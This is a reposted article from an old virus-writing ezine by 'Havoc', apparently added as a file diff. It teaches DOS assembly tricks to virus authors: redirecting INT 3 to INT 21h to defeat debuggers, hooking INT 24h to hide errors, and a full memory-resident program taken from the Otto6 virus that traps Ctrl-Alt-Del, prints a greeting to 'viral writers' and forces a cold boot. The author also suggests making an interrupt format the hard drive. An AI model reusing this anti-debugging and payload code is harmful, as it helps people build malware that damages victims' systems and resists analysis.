@@ -1,0 +1,248 @@
+Source — SOURCE00.008 - Programming Tricks
+
+SOURCE00.008 - Programming Tricks
+eZine lover (@eZine)
+Published in 
+Source
+ · 4 years ago
+
+There are many possible tricks, but I won't get into all of them. The one thing that you really need to know, is that all debuggers won't call interrupt 8, and only debuggers call interrupts 1 and 3. Using this knowledge, you should be able to come up with some interesting solutions to your problem of people trying to get your source code.
+
+Take this code for example:
+
+   mov     ax,3521h                ; Get the INT 21h address 
+   int     21h                     ; Do it! 
+
+   push    es                      ; Move the extra segment to the 
+   pop     ds                      ; Data segment 
+   xchg    bx, dx                  ; Set up the INT 21h address 
+   mov     ax, 2503h               ; This will make INT 21h = INT 3 
+   int     21h                     ; Do it!
+
+
+It's one that I prefer to use. Anybody who actually knows anything, will realize what you're doing, and single-step over this code, but there are people who don't know what is going on, and who will consequently infect their system. This code has a double value. Not only will it fuck up the debugger when they try to trace through it, but it will also make your code smaller if you use interrupt 21h a lot. The reason? It's very elementary, INT 21h is two bytes long 'CD 21', but interrupt 3 is only 'CC'. So, after you code this, just use int 3, instead of int 21h. The code is 14 bytes in length, so if you use int 21h 15 times or more, then the code is definatly worth it.
+
+Another trick is for those annoying errors of INT 24h, like general error, etc. If your virus is of that nature, that this may happen when someone runs the file, then use this code:
+
+        mov     ax, 3524h               ; Get INT 24h address 
+        int     3h                      ; The 'Old' INT 21h 
+
+        push    cs                      ; The code needs CS = DS 
+        pop     ds 
+        lea     dx, [bp+INT24]          ; Set up the new INT 24h 
+        mov     ax, 2524h               ; Function 25 - Set INT 
+        int     3h                      ; Do it! 
+
+INT24: 
+        mov     al, 0003h               ; This is the new INT 24h 
+        iret                            ; Interrupt Return 
+
+
+
+You could also disable other interrupts, or have them do whatever you want. Maybe you want to set interrupt one to format the hard drive or something. Or, you could get creative, like this program:
+
+.model  tiny 
+.code 
+org     100h 
+
+ 
+begin:  mov     ah,9                            ; Print the message 
+        mov     dx,offset logon                 ; Load the message into mem. 
+        int     21h                             ; Print it! 
+
+        mov     ax, 0B0B0h                      ; Check to see if we're in mem 
+        int     9                               ; The trapped vector 
+        cmp     cx, 0B0B0h                      ; The check byte 
+        jz      exit                            ; If we're in mem., then quit 
+
+        mov     ax, 3509h                       ; Get the address for int 9 
+        int     21h                             ; Do it! 
+
+        mov     word ptr [old9+1], bx           ; Save the segment:offset for 
+        mov     word ptr [old9+3], es           ; for later use 
+
+        mov     ax, 2509h                       ; Set int vector 
+        mov     dx, offset int9                 ; To OUR int 9 
+        int     21h                             ; Do it! 
+
+        mov     dx, offset last                 ; Set last byte to keep in mem 
+        int     27h                             ; Go TSR 
+
+exit:   int     20h 
+
+int9:   cmp     ax, 0B0Bh                       ; Function to check TSR 
+        jnz     cont                            ; If not that func, then cont. 
+        xchg     ax,cx                          ; Set reg so we don't go TSR 2x 
+        IRet                                    ; Return 
+
+cont: 
+        push    ax bx ds 
+
+        xor     ax,ax 
+        mov     ds,ax                                   ; Clear the Data seg. 
+        in      al,60h                                  ; get keyboard input 
+        mov     bl, byte ptr ds:[0417h]                 ; get shift status 
+        test    bl,08                                   ; alt pressed? 
+        jz      bye                                     ; no 
+        test    bl,04                                   ; ctrl pressed? 
+        jz      bye 
+        cmp     al, 53h                                 ; delete? 
+        jnz     bye                                     ; nope! 
+        and     bl,0F3h                                 ; mask off bits 
+        mov     byte ptr ds:[0417h],bl                  ; place in bios 
+        jmp     ok                                      ; go on 
+
+bye: 
+        pop     ds bx ax                                ; remove registers 
+        ; jmp     return                                ; more wierd 
+        db      0e9h, 20h, 00                           ; encoding! 
+
+ok: 
+        push    cs                                      ; ds = cs 
+        pop     ds 
+
+        mov     ax,3                                    ; 80x25 text mode 
+        int     10h 
+
+        mov     ah,2                                    ; set cpos 
+        mov     bh,0 
+        mov     dx,0A14h                                ; 10,20 
+        int     10h 
+
+        mov     si,offset ourbyte 
+looper: 
+        loop    looper 
+
+        lodsb                                           ; load string byte 
+
+        cmp     al,0                                    ; end of string? 
+        je      coldbootus                              ; yes 
+
+        mov     ah,0Eh                                  ; display char in al 
+        int     10h 
+
+        jmp     looper 
+
+return: 
+old9    db      0EAh                                    ; JMP FAR PTR 
+        dd      00000000                                ; Int 9h 
+
+ourbyte db      'Greetings to all viral writers!',0 
+logon   db      7,7,7,'I aM a CooLie!!!$' 
+
+coldbootus: 
+        mov     dx,28h 
+        mov     ds,dx                                   ; DS = 0028h 
+        mov     word ptr ds:[0072h],0                   ; DS:0072h=0 
+        db      0EAh                                    ; JMP FAR PTR 
+        db      00h, 00h, 0FFh, 0FFh                    ; Cold Boot Vector 
+
+endofit: 
+        end     begin 
+
+<EOC>
+
+
+What it will do, is go memory resident, beep three times and print 'I aM a CooLie!!!' on the screen. When you press ALT-CTRL-DEL, it will intercept the function, and print 'Greetings to all viral writters!', then do a coldboot. It was taken from the Otto6 Virus, disassembled by The Additude Adjuster of Virulent Graffiti. There is no limit to what a virus can do. It's limited only by your imagination.
+
+- Havoc
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+SOURCE00.001 - Local News: Trinity Gets Busted!
+Source
+@eZine • 4 years ago
+SOURCE00.NXT - What's Next, for Issue 01
+Source
+@eZine • 4 years ago
+SOURCE00.010 - Hacking Into Meridian Voice Mail Systems!
+Source
+@eZine • 4 years ago
+SOURCE00.009 - Hacking Calling Cards
+Source
+@eZine • 4 years ago
+SOURCE00.007 - Picky, Picky, Picky!
+Source
+@eZine • 4 years ago
+SOURCE00.005 - The 405 Virus [Source/Debug Script]
+Source
+@eZine • 4 years ago
+SOURCE00.006 - The Devils Dance Virus [Source/Debug Script]
+Source
+@eZine • 4 years ago
+SOURCE00.002 - Boot Sector Viruses Explained
+Source
+@eZine • 4 years ago
+SOURCE00.004 - The Hydra8 Virus [Source/Debug Script]
+Source
+@eZine • 4 years ago
+SOURCE00.003 - The Cancer Virus [Source/Debug Script]
+Source
+@eZine • 4 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
